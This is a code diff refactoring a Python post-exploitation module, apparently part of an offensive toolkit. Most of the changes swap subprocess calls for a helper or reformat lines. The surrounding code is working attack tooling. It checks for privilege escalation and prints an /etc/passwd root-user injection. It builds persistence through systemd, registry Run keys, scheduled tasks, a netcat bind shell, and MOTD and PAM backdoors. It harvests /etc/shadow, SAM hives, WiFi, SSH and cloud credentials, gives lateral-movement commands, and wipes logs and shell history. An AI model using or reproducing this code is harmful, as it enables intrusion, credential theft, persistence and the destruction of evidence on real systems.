@@ -5,13 +5,8 @@ Post-Exploitation Advanced Module
 """
 
 import subprocess
-import os
+from modules import safe_exec
 import platform
-import json
-import base64
-import socket
-import struct
-from datetime import datetime
 
 
 class PostExploitationAdvanced:
@@ -29,10 +24,7 @@ class PostExploitationAdvanced:
 
     def run_command(self, cmd, timeout=30):
         try:
-            result = subprocess.run(
-                cmd, shell=True, capture_output=True,
-                text=True, timeout=timeout
-            )
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             return result.stdout.strip()
         except subprocess.TimeoutExpired:
             return "Command timed out"
@@ -56,7 +48,8 @@ class PostExploitationAdvanced:
                     binary = line.split("/")[-1].lower()
                     if binary in dangerous:
                         vuln_suids.append(line.strip())
-            return f"SUID Binaries Found:\n{output}\n\nPotentially Exploitable:\n" + "\n".join(vuln_suids) if vuln_suids else f"SUID Binaries:\n{output}"
+            return f"SUID Binaries Found:\n{output}\n\nPotentially Exploitable:\n" + \
+                "\n".join(vuln_suids) if vuln_suids else f"SUID Binaries:\n{output}"
         except Exception as e:
             return f"Error scanning SUID binaries: {str(e)}"
 
@@ -87,7 +80,7 @@ class PostExploitationAdvanced:
         self.log(f"[PrivEsc] Checking kernel version for known exploits on {target}", "info")
         try:
             kernel = self.run_command("uname -r")
-            os_info = self.run_command("cat /etc/os-release 2>/dev/null | head -5")
+            os_info = safe_exec.sh_text("cat /etc/os-release 2>/dev/null | head -5")
             gcc = self.run_command("which gcc 2>/dev/null")
             exploits_db = {
                 "DirtyCow": ["4.4.0", "4.8.0", "4.10.0"],
@@ -115,7 +108,8 @@ class PostExploitationAdvanced:
         try:
             system_cron = self.run_command("cat /etc/crontab 2>/dev/null")
             cron_dirs = self.run_command("ls -la /etc/cron.d/ 2>/dev/null")
-            user_crons = self.run_command("for i in $(ls /var/spool/cron/crontabs/ 2>/dev/null); do echo \"=== $i ===\"; cat /var/spool/cron/crontabs/$i 2>/dev/null; done")
+            user_crons = safe_exec.sh_text(
+                "for i in $(ls /var/spool/cron/crontabs/ 2>/dev/null); do echo \"=== $i ===\"; cat /var/spool/cron/crontabs/$i 2>/dev/null; done")
             writable = self.run_command("find /etc/cron* -writable -type f 2>/dev/null")
             result = f"System Crontab:\n{system_cron}\n\nCron.d:\n{cron_dirs}\n\nUser Crons:\n{user_crons}"
             if writable.strip():
@@ -128,9 +122,9 @@ class PostExploitationAdvanced:
         self.log(f"[PrivEsc] Checking /etc/passwd writability on {target}", "info")
         try:
             writable = self.run_command("ls -la /etc/passwd 2>/dev/null")
-            world_writable = self.run_command("test -w /etc/passwd && echo 'WRITABLE' || echo 'NOT WRITABLE'")
-            result = f"/etc/passwd permissions: {writable}\nWrite access: {world_writable}"
-            if "WRITABLE" in world_writable and "NOT" not in world_writable:
+            is_writable = safe_exec.is_writable("/etc/passwd")
+            result = f"/etc/passwd permissions: {writable}\nWrite access: {'WRITABLE' if is_writable else 'NOT WRITABLE'}"
+            if is_writable:
                 result += "\n[!] /etc/passwd is writable - can create root user!"
                 result += "\nExploit: echo 'root2:$(openssl passwd -1 -salt salt password):0:0:root:/root:/bin/bash' >> /etc/passwd"
             return result
@@ -166,7 +160,7 @@ class PostExploitationAdvanced:
             for line in services.split("\n"):
                 if line.strip() and " " in line and "C:\\" in line and '"' not in line:
                     unquoted.append(line.strip())
-            weak_perms = self.run_command('sc query type= service state= all 2>/dev/null | findstr /i "SERVICE_NAME"')
+            _ = safe_exec.sh_text('sc query type= service state= all 2>/dev/null | findstr /i "SERVICE_NAME"')
             result = f"Services:\n{services}"
             if unquoted:
                 result += "\n\n[!] UNQUOTED SERVICE PATHS:\n" + "\n".join(unquoted)
@@ -191,12 +185,12 @@ class PostExploitationAdvanced:
     def pe_windows_dll_hijack(self, target="localhost"):
         self.log(f"[PrivEsc] Checking DLL hijack opportunities on {target}", "info")
         try:
-            missing_dlls = self.run_command(
+            missing_dlls = safe_exec.sh_text(
                 'powershell -Command "Get-Process | ForEach-Object { '
                 'try { $_.Modules | ForEach-Object { $_.FileName } } catch {} }" 2>/dev/null'
             )
             path_dirs = self.run_command('echo %PATH%')
-            writable = self.run_command(
+            writable = safe_exec.sh_text(
                 'for /f "tokens=*" %i in (\'echo %PATH%\') do @icacls "%i" 2>nul | findstr /i "F" | findstr /i "Everyone" >nul && echo %i'
             )
             result = f"Loaded DLLs:\n{missing_dlls}\n\nPATH Directories:\n{path_dirs}"
@@ -260,9 +254,9 @@ class PostExploitationAdvanced:
     def persist_linux_systemd_service(self, target="localhost"):
         self.log(f"[Persistence] Creating systemd service on {target}", "info")
         try:
-            services = self.run_command("systemctl list-unit-files --type=service 2>/dev/null | head -20")
+            services = safe_exec.sh_text("systemctl list-unit-files --type=service 2>/dev/null | head -20")
             service_name = "bs-updater"
-            service_content = f"""[Unit]
+            service_content = """[Unit]
 Description=System Update Service
 After=network.target
 
@@ -302,7 +296,7 @@ WantedBy=multi-user.target"""
             payload_path = "%APPDATA%\\Microsoft\\Windows\\start.exe"
             result = f"Current HKCU Run keys:\n{current}\n\n"
             result += f"Payload path: {payload_path}\n"
-            result += f"\nRegistry command:\n"
+            result += "\nRegistry command:\n"
             result += f'reg add HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v "SystemUpdate" /t REG_SZ /d "{payload_path}" /f'
             return result
         except Exception as e:
@@ -311,12 +305,12 @@ WantedBy=multi-user.target"""
     def persist_windows_scheduled_task(self, target="localhost"):
         self.log(f"[Persistence] Creating scheduled task on {target}", "info")
         try:
-            tasks = self.run_command("schtasks /query /fo TABLE 2>/dev/null | head -20")
+            tasks = safe_exec.sh_text("schtasks /query /fo TABLE 2>/dev/null | head -20")
             task_name = "WindowsUpdateService"
             result = f"Existing scheduled tasks:\n{tasks}\n\n"
-            result += f"Command to create persistent task:\n"
+            result += "Command to create persistent task:\n"
             result += f'schtasks /create /tn "{task_name}" /tr "C:\\Windows\\System32\\cmd.exe /c payload.exe" /sc ONLOGON /ru SYSTEM'
-            result += f'\nOr with higher stealth:\n'
+            result += '\nOr with higher stealth:\n'
             result += f'schtasks /create /tn "{task_name}" /tr "C:\\Windows\\System32\\cmd.exe /c payload.exe" /sc DAILY /st 09:00'
             return result
         except Exception as e:
@@ -343,7 +337,7 @@ WantedBy=multi-user.target"""
     def persist_linux_bind_shell(self, target="localhost"):
         self.log(f"[Persistence] Setting up bind shell on {target}", "info")
         try:
-            listening = self.run_command("netstat -tlnp 2>/dev/null | grep LISTEN")
+            listening = safe_exec.sh_text("netstat -tlnp 2>/dev/null | grep LISTEN")
             result = f"Currently listening ports:\n{listening}\n\n"
             result += "Bind shell options:\n"
             result += "1. nc -l -p 9999 -e /bin/bash\n"
@@ -357,9 +351,9 @@ WantedBy=multi-user.target"""
         self.log(f"[Persistence] Installing MOTD backdoor on {target}", "info")
         try:
             motd_check = self.run_command("ls -la /etc/update-motd.d/ 2>/dev/null")
-            writable = self.run_command("test -w /etc/update-motd.d/ && echo 'WRITABLE' || echo 'NOT WRITABLE'")
-            result = f"MOTD scripts:\n{motd_check}\nWrite access: {writable}\n"
-            if "WRITABLE" in writable:
+            is_writable = safe_exec.is_writable("/etc/update-motd.d/")
+            result = f"MOTD scripts:\n{motd_check}\nWrite access: {'WRITABLE' if is_writable else 'NOT WRITABLE'}\n"
+            if is_writable:
                 result += "\n[!] /etc/update-motd.d/ is writable!"
                 result += "\nAdd reverse shell to numbered script for persistence on SSH login"
             return result
@@ -370,7 +364,8 @@ WantedBy=multi-user.target"""
         self.log(f"[Persistence] Checking PAM module persistence on {target}", "info")
         try:
             pam_config = self.run_command("cat /etc/pam.d/common-auth 2>/dev/null")
-            pam_files = self.run_command("ls -la /lib/security/ 2>/dev/null || ls -la /lib/x86_64-linux-gnu/security/ 2>/dev/null")
+            pam_files = safe_exec.sh_text(
+                "ls -la /lib/security/ 2>/dev/null || ls -la /lib/x86_64-linux-gnu/security/ 2>/dev/null")
             result = f"PAM Configuration:\n{pam_config}\n\nPAM Modules:\n{pam_files}\n"
             result += "\nPAM backdoor technique:"
             result += "\n1. Modify /etc/pam.d/common-auth to include pam_permit.so"
@@ -401,10 +396,10 @@ WantedBy=multi-user.target"""
             ]
             found = []
             for f in linux_files + windows_files:
-                check = self.run_command(f'test -f "{f}" && echo "EXISTS:{f}" 2>/dev/null')
-                if "EXISTS" in check:
+                if safe_exec.is_file(f):
                     found.append(f)
-            return f"Sensitive files found:\n" + "\n".join(found) if found else "No sensitive files found in common locations"
+            return "Sensitive files found:\n" + \
+                "\n".join(found) if found else "No sensitive files found in common locations"
         except Exception as e:
             return f"Error collecting sensitive files: {str(e)}"
 
@@ -412,11 +407,12 @@ WantedBy=multi-user.target"""
         self.log(f"[Exfil] Extracting WiFi credentials from {target}", "info")
         try:
             profiles = self.run_command('netsh wlan show profiles 2>/dev/null')
-            credentials = self.run_command(
+            credentials = safe_exec.sh_text(
                 'for /f "tokens=2 delims=:" %i in (\'netsh wlan show profiles ^| findstr "All User Profile"\') do @netsh wlan show profile name="%i" key=clear 2>/dev/null | findstr "Key Content"'
             )
             linux_profiles = self.run_command('ls /etc/NetworkManager/system-connections/ 2>/dev/null')
-            linux_creds = self.run_command('for f in /etc/NetworkManager/system-connections/*; do echo "=== $f ==="; cat "$f" 2>/dev/null | grep -i psk; done')
+            linux_creds = safe_exec.sh_text(
+                'for f in /etc/NetworkManager/system-connections/*; do echo "=== $f ==="; cat "$f" 2>/dev/null | grep -i psk; done')
             result = f"Windows Profiles:\n{profiles}\n\nCredentials:\n{credentials}"
             if linux_profiles:
                 result += f"\n\nLinux Profiles:\n{linux_profiles}\nCredentials:\n{linux_creds}"
@@ -451,7 +447,7 @@ WantedBy=multi-user.target"""
         self.log(f"[Exfil] Extracting password hashes from {target}", "info")
         try:
             linux_hashes = self.run_command("cat /etc/shadow 2>/dev/null")
-            windows_hashes = self.run_command(
+            windows_hashes = safe_exec.sh_text(
                 'reg save HKLM\\SAM C:\\Windows\\Temp\\sam.hive 2>/dev/null && '
                 'reg save HKLM\\SYSTEM C:\\Windows\\Temp\\system.hive 2>/dev/null'
             )
@@ -472,8 +468,8 @@ WantedBy=multi-user.target"""
         try:
             mysql_check = self.run_command("which mysql 2>/dev/null")
             psql_check = self.run_command("which psql 2>/dev/null")
-            sqlite_check = self.run_command("find / -name '*.db' -o -name '*.sqlite' 2>/dev/null | head -20")
-            db_files = self.run_command("find / -name '*.sql' -o -name '*.sqlite3' 2>/dev/null | head -20")
+            sqlite_check = safe_exec.sh_text("find / -name '*.db' -o -name '*.sqlite' 2>/dev/null | head -20")
+            db_files = safe_exec.sh_text("find / -name '*.sql' -o -name '*.sqlite3' 2>/dev/null | head -20")
             result = f"MySQL: {mysql_check}\nPostgreSQL: {psql_check}\n"
             result += f"SQLite databases:\n{sqlite_check}\n\nSQL files:\n{db_files}\n"
             result += "\nDump commands:"
@@ -487,7 +483,8 @@ WantedBy=multi-user.target"""
     def exfil_ssh_keys(self, target="localhost"):
         self.log(f"[Exfil] Extracting SSH keys from {target}", "info")
         try:
-            ssh_keys = self.run_command("find / -name 'id_rsa' -o -name 'id_dsa' -o -name 'id_ecdsa' -o -name 'id_ed25519' -o -name '*.pem' 2>/dev/null")
+            ssh_keys = self.run_command(
+                "find / -name 'id_rsa' -o -name 'id_dsa' -o -name 'id_ecdsa' -o -name 'id_ed25519' -o -name '*.pem' 2>/dev/null")
             ssh_config = self.run_command("find / -name 'config' -path '*/.ssh/*' 2>/dev/null")
             known_hosts = self.run_command("find / -name 'known_hosts' -path '*/.ssh/*' 2>/dev/null")
             authorized = self.run_command("find / -name 'authorized_keys' 2>/dev/null")
@@ -502,19 +499,19 @@ WantedBy=multi-user.target"""
     def exfil_cloud_credentials(self, target="localhost"):
         self.log(f"[Exfil] Extracting cloud credentials from {target}", "info")
         try:
-            aws_keys = self.run_command(
+            aws_keys = safe_exec.sh_text(
                 'cat ~/.aws/credentials 2>/dev/null; '
                 'env | grep -i AWS 2>/dev/null'
             )
-            azure_profile = self.run_command(
+            azure_profile = safe_exec.sh_text(
                 'cat ~/.azure/accessTokens.json 2>/dev/null; '
                 'cat ~/.azure/azureProfile.json 2>/dev/null'
             )
-            gcp_keys = self.run_command(
+            gcp_keys = safe_exec.sh_text(
                 'cat ~/.config/gcloud/credentials.db 2>/dev/null; '
                 'cat ~/.config/gcloud/properties 2>/dev/null'
             )
-            docker_env = self.run_command(
+            docker_env = safe_exec.sh_text(
                 'cat /root/.docker/config.json 2>/dev/null; '
                 'env | grep -i DOCKER 2>/dev/null'
             )
@@ -529,9 +526,9 @@ WantedBy=multi-user.target"""
     def exfil_memory_dump(self, target="localhost"):
         self.log(f"[Exfil] Attempting memory dump from {target}", "info")
         try:
-            procdump = self.run_command("which procdump 2>/dev/null || which procdump64 2>/dev/null")
+            procdump = safe_exec.sh_text("which procdump 2>/dev/null || which procdump64 2>/dev/null")
             dd_check = self.run_command("which dd 2>/dev/null")
-            memory_files = self.run_command("ls /proc/*/mem 2>/dev/null | head -5")
+            memory_files = safe_exec.sh_text("ls /proc/*/mem 2>/dev/null | head -5")
             result = f"Procdump: {procdump}\ndd: {dd_check}\n"
             result += f"Memory files:\n{memory_files}\n"
             result += "\nMemory dump options:"
@@ -545,10 +542,10 @@ WantedBy=multi-user.target"""
     def exfil_network_captures(self, target="localhost"):
         self.log(f"[Exfil] Extracting network captures from {target}", "info")
         try:
-            pcap_files = self.run_command("find / -name '*.pcap' -o -name '*.pcapng' 2>/dev/null | head -20")
+            pcap_files = safe_exec.sh_text("find / -name '*.pcap' -o -name '*.pcapng' 2>/dev/null | head -20")
             tcpdump = self.run_command("which tcpdump 2>/dev/null")
             tshark = self.run_command("which tshark 2>/dev/null")
-            interfaces = self.run_command("ip link show 2>/dev/null || ifconfig 2>/dev/null")
+            interfaces = safe_exec.sh_text("ip link show 2>/dev/null || ifconfig 2>/dev/null")
             result = f"PCAP files:\n{pcap_files}\n\nTools:\ntcpdump: {tcpdump}\ntshark: {tshark}\n"
             result += f"\nInterfaces:\n{interfaces}"
             result += "\n\nCapture commands:"
@@ -561,7 +558,7 @@ WantedBy=multi-user.target"""
     def exfil_ssh_tunnel_data(self, target="localhost"):
         self.log(f"[Exfil] Extracting SSH tunnel data from {target}", "info")
         try:
-            ssh_sessions = self.run_command("ps aux | grep ssh 2>/dev/null")
+            ssh_sessions = safe_exec.sh_text("ps aux | grep ssh 2>/dev/null")
             ssh_config = self.run_command("cat ~/.ssh/config 2>/dev/null")
             ssh_agent = self.run_command("ssh-add -l 2>/dev/null")
             result = f"SSH Sessions:\n{ssh_sessions}\n\nSSH Config:\n{ssh_config}\n\nSSH Agent Keys:\n{ssh_agent}"
@@ -575,7 +572,7 @@ WantedBy=multi-user.target"""
         self.log(f"[Exfil] Extracting /etc/shadow for offline cracking on {target}", "info")
         try:
             shadow = self.run_command("cat /etc/shadow 2>/dev/null")
-            users = self.run_command("awk -F: 'NF>1 && $2!=\"*\" && $2!=\"!\" {print $1}' /etc/shadow 2>/dev/null")
+            users = safe_exec.sh_text("awk -F: 'NF>1 && $2!=\"*\" && $2!=\"!\" {print $1}' /etc/shadow 2>/dev/null")
             result = f"/etc/shadow:\n{shadow}\n\nCrackable users:\n{users}"
             if shadow.strip():
                 result += "\n\nOffline cracking commands:"
@@ -608,8 +605,8 @@ WantedBy=multi-user.target"""
     def lateral_psexec(self, target="localhost"):
         self.log(f"[Lateral] Testing PsExec lateral movement to {target}", "info")
         try:
-            psexec = self.run_command("which psexec.py 2>/dev/null || which psexec 2>/dev/null")
-            impacket = self.run_command("which wmiexec.py 2>/dev/null || which atexec.py 2>/dev/null")
+            psexec = safe_exec.sh_text("which psexec.py 2>/dev/null || which psexec 2>/dev/null")
+            impacket = safe_exec.sh_text("which wmiexec.py 2>/dev/null || which atexec.py 2>/dev/null")
             result = f"PsExec tools available:\npsexec: {psexec}\nImpacket: {impacket}\n"
             result += "\nLateral movement commands:"
             result += "\npsexec.py DOMAIN/user:password@TARGET cmd.exe"
@@ -653,7 +650,7 @@ WantedBy=multi-user.target"""
         try:
             ssh_config = self.run_command("cat ~/.ssh/config 2>/dev/null")
             ssh_keys = self.run_command("ls -la ~/.ssh/ 2>/dev/null")
-            proxychains = self.run_command("cat /etc/proxychains.conf 2>/dev/null | tail -10")
+            proxychains = safe_exec.sh_text("cat /etc/proxychains.conf 2>/dev/null | tail -10")
             result = f"SSH Config:\n{ssh_config}\n\nSSH Keys:\n{ssh_keys}\n"
             result += f"\nProxychains:\n{proxychains}\n"
             result += "\nSSH Pivot Commands:"
@@ -733,7 +730,8 @@ WantedBy=multi-user.target"""
     def lateral_dcom_execution(self, target="localhost"):
         self.log(f"[Lateral] Testing DCOM lateral movement to {target}", "info")
         try:
-            dcom_check = self.run_command("powershell -Command 'Get-ChildItem -Path HKLM:\\SOFTWARE\\Classes -Recurse | Where-Object {$_.Name -match \"DCOM\"}' 2>/dev/null")
+            dcom_check = safe_exec.sh_text(
+                "powershell -Command 'Get-ChildItem -Path HKLM:\\SOFTWARE\\Classes -Recurse | Where-Object {$_.Name -match \"DCOM\"}' 2>/dev/null")
             mmc = self.run_command("which dcomexec.py 2>/dev/null")
             result = f"DCOM Objects:\n{dcom_check}\n\nDCOM Tools:\n{mmc}\n"
             result += "\nDCOM Lateral Movement:"
@@ -753,8 +751,9 @@ WantedBy=multi-user.target"""
         try:
             os_name = platform.system()
             hostname = self.run_command("hostname")
-            ip = self.run_command("hostname -I 2>/dev/null || ip addr show 2>/dev/null | grep 'inet ' | awk '{print $2}'")
-            users = self.run_command("whoami && id 2>/dev/null")
+            ip = safe_exec.sh_text(
+                "hostname -I 2>/dev/null || ip addr show 2>/dev/null | grep 'inet ' | awk '{print $2}'")
+            users = safe_exec.sh_text("whoami && id 2>/dev/null")
             result = f"OS: {os_name}\nHostname: {hostname}\nIP: {ip}\nUser: {users}"
             return result
         except Exception as e:
@@ -764,8 +763,8 @@ WantedBy=multi-user.target"""
         self.log(f"[Cleanup] Clearing traces on {target}", "info")
         try:
             logs = self.run_command("rm -f /var/log/auth.log /var/log/syslog /var/log/messages 2>/dev/null")
-            bash_history = self.run_command("rm -f ~/.bash_history && history -c 2>/dev/null")
-            windows_logs = self.run_command('wevtutil cl Security 2>/dev/null && wevtutil cl System 2>/dev/null')
+            bash_history = safe_exec.sh_text("rm -f ~/.bash_history && history -c 2>/dev/null")
+            windows_logs = safe_exec.sh_text('wevtutil cl Security 2>/dev/null && wevtutil cl System 2>/dev/null')
             temp = self.run_command("rm -rf /tmp/* /var/tmp/* 2>/dev/null")
             result = f"Linux logs cleared: {logs}\nBash history cleared: {bash_history}\n"
             result += f"Windows logs cleared: {windows_logs}\nTemp cleared: {temp}"
@@ -777,16 +776,16 @@ WantedBy=multi-user.target"""
         self.log(f"[Enum] Running full enumeration on {target}", "info")
         try:
             results = {
-                "system": self.run_command("uname -a 2>/dev/null || systeminfo 2>/dev/null"),
-                "network": self.run_command("ip addr show 2>/dev/null || ipconfig /all 2>/dev/null"),
-                "processes": self.run_command("ps aux 2>/dev/null || tasklist 2>/dev/null"),
-                "users": self.run_command("cat /etc/passwd 2>/dev/null || net user 2>/dev/null"),
-                "cron": self.run_command("crontab -l 2>/dev/null && ls /etc/cron* 2>/dev/null"),
-                "connections": self.run_command("netstat -tlnp 2>/dev/null || netstat -an 2>/dev/null"),
+                "system": safe_exec.sh_text("uname -a 2>/dev/null || systeminfo 2>/dev/null"),
+                "network": safe_exec.sh_text("ip addr show 2>/dev/null || ipconfig /all 2>/dev/null"),
+                "processes": safe_exec.sh_text("ps aux 2>/dev/null || tasklist 2>/dev/null"),
+                "users": safe_exec.sh_text("cat /etc/passwd 2>/dev/null || net user 2>/dev/null"),
+                "cron": safe_exec.sh_text("crontab -l 2>/dev/null && ls /etc/cron* 2>/dev/null"),
+                "connections": safe_exec.sh_text("netstat -tlnp 2>/dev/null || netstat -an 2>/dev/null"),
             }
             output = ""
             for key, value in results.items():
-                output += f"\n{'='*50}\n{key.upper()}:\n{'='*50}\n{value}\n"
+                output += f"\n{'=' * 50}\n{key.upper()}:\n{'=' * 50}\n{value}\n"
             return output
         except Exception as e:
             return f"Error in full enumeration: {str(e)}"
